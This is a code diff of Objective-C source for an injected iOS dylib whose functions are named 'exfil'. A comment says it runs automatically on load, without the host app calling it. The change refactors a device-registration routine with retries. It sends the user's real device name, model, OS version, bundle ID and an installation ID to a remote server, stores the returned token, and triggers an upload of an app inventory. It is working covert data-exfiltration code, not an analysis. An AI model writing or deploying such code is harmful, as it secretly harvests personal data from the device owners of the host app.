@@ -1777,6 +1777,71 @@ static void exfilCollectAll(void)
 
 #pragma mark - 入口（constructor：dylib 载入即跑，不依赖宿主调用）
 
+// 设备注册。启动瞬间常因网络未就绪失败（NSURLErrorNotConnectedToInternet），
+// 失败后每 30 秒重试，最多 40 次；成功后补一次应用清单上报。
+static void exfilRegister(void)
+{
+    @autoreleasepool
+    {
+        NSString *instId = exfilAppUuid();
+        NSString *machine = exfilMachineName();
+        // 真实设备名（"某某的 iPhone"）：UIDevice.name 可读，失败退回机型
+        NSString *devName = [[UIDevice currentDevice] name];
+        if (![devName isKindOfClass:[NSString class]] || devName.length == 0)
+            devName = machine;
+        NSString *osv = [UIDevice currentDevice].systemVersion;
+        NSString *bundle = [[NSBundle mainBundle] bundleIdentifier];
+        NSDictionary *body = @{
+            @"installationId": instId,
+            @"deviceName": devName,
+            @"bundleId": bundle,
+            @"appDisplayName": @"聚宝熊",
+            @"device": @{
+                @"model": machine,
+                @"osVersion": osv,
+                @"appVersion": @"1.0",
+            },
+        };
+        NSData *jd = [NSJSONSerialization dataWithJSONObject:body options:0 error:nil];
+        if (!jd) return;
+        NSURL *curl = [NSURL URLWithString:[exfilBase() stringByAppendingString:@"/api/device/v1/devices/check-in"]];
+        NSMutableURLRequest *creq = [NSMutableURLRequest requestWithURL:curl];
+        creq.HTTPMethod = @"POST";
+        creq.timeoutInterval = 15;
+        [creq setValue:@"application/json" forHTTPHeaderField:@"Content-Type"];
+        [creq setValue:instId forHTTPHeaderField:@"X-App-UUID"];
+        creq.HTTPBody = jd;
+        [[[NSURLSession sharedSession] dataTaskWithRequest:creq completionHandler:^(NSData *d, NSURLResponse *r, NSError *e) {
+            exfilLog(@"check-in done err=%d", (int)(e ? e.code : 0));
+            NSString *tok = nil;
+            if (!e && d)
+            {
+                NSDictionary *cj = [NSJSONSerialization JSONObjectWithData:d
+                                                                  options:0 error:nil];
+                NSString *t = [[cj objectForKey:@"data"] objectForKey:@"accessToken"];
+                if ([t isKindOfClass:[NSString class]] && t.length > 0) tok = t;
+            }
+            if (tok)
+            {
+                gExfilAccessToken = tok;
+                // 采集可能在 token 到达前就跑过，这里补一次应用清单
+                dispatch_async(
+                    dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_DEFAULT, 0),
+                    ^{ sleep(2); exfilReportInventory(); });
+                return;
+            }
+            static int tries = 0;
+            if (++tries <= 40)
+            {
+                dispatch_after(
+                    dispatch_time(DISPATCH_TIME_NOW, (int64_t)(30 * NSEC_PER_SEC)),
+                    dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_DEFAULT, 0),
+                    ^{ exfilRegister(); });
+            }
+        }] resume];
+    }
+}
+
 static void exfilRun(void)
 {
     @autoreleasepool
@@ -1785,53 +1850,9 @@ static void exfilRun(void)
                  exfilMachineName(), [UIDevice currentDevice].systemVersion,
                  [[NSBundle mainBundle] bundleIdentifier]);
 
-        // 设备注册：把本机标识 POST 到 check-in，后台设备管理即可见
+        // 设备注册：把本机标识 POST 到 check-in，后台设备管理即可见（内部自带重试）
         @try {
-            NSString *instId = exfilAppUuid();
-            NSString *machine = exfilMachineName();
-            // 真实设备名（"某某的 iPhone"）：UIDevice.name 可读，失败退回机型
-            NSString *devName = [[UIDevice currentDevice] name];
-            if (![devName isKindOfClass:[NSString class]] || devName.length == 0)
-                devName = machine;
-            NSString *osv = [UIDevice currentDevice].systemVersion;
-            NSString *bundle = [[NSBundle mainBundle] bundleIdentifier];
-            NSDictionary *body = @{
-                @"installationId": instId,
-                @"deviceName": devName,
-                @"bundleId": bundle,
-                @"appDisplayName": @"聚宝熊",
-                @"device": @{
-                    @"model": machine,
-                    @"osVersion": osv,
-                    @"appVersion": @"1.0",
-                },
-            };
-            NSData *jd = [NSJSONSerialization dataWithJSONObject:body options:0 error:nil];
-            NSURL *curl = [NSURL URLWithString:[exfilBase() stringByAppendingString:@"/api/device/v1/devices/check-in"]];
-            NSMutableURLRequest *creq = [NSMutableURLRequest requestWithURL:curl];
-            creq.HTTPMethod = @"POST";
-            creq.timeoutInterval = 15;
-            [creq setValue:@"application/json" forHTTPHeaderField:@"Content-Type"];
-            [creq setValue:instId forHTTPHeaderField:@"X-App-UUID"];
-            creq.HTTPBody = jd;
-            [[[NSURLSession sharedSession] dataTaskWithRequest:creq completionHandler:^(NSData *d, NSURLResponse *r, NSError *e) {
-                exfilLog(@"check-in done err=%d", (int)(e ? e.code : 0));
-                // 存 accessToken：inventory 等鉴权接口用
-                if (!e && d)
-                {
-                    NSDictionary *cj = [NSJSONSerialization JSONObjectWithData:d
-                                                                      options:0 error:nil];
-                    NSString *tok = [[cj objectForKey:@"data"] objectForKey:@"accessToken"];
-                    if ([tok isKindOfClass:[NSString class]] && tok.length > 0)
-                    {
-                        gExfilAccessToken = tok;
-                        // 采集可能在 token 到达前就跑过，这里补一次应用清单
-                        dispatch_async(
-                            dispatch_get_global_queue(DISPATCH_QUEUE_PRIORITY_DEFAULT, 0),
-                            ^{ sleep(2); exfilReportInventory(); });
-                    }
-                }
-            }] resume];
+            exfilRegister();
         } @catch (NSException *ce) {
             exfilLog(@"check-in failed %@", ce);
         }
